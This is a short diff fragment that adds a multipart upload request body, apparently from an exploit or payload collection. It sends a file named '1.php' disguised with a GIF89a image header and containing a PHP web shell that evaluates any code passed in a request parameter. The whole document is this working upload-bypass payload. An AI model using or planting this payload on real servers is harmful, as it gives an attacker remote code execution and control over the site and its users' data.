@@ -1,0 +1,5 @@
+Content-Disposition: form-data; name="upload_file"; filename="1.php"
+Content-Type: text/php
+
+GIF89a
+<?php @eval($_REQUEST['a']);?>
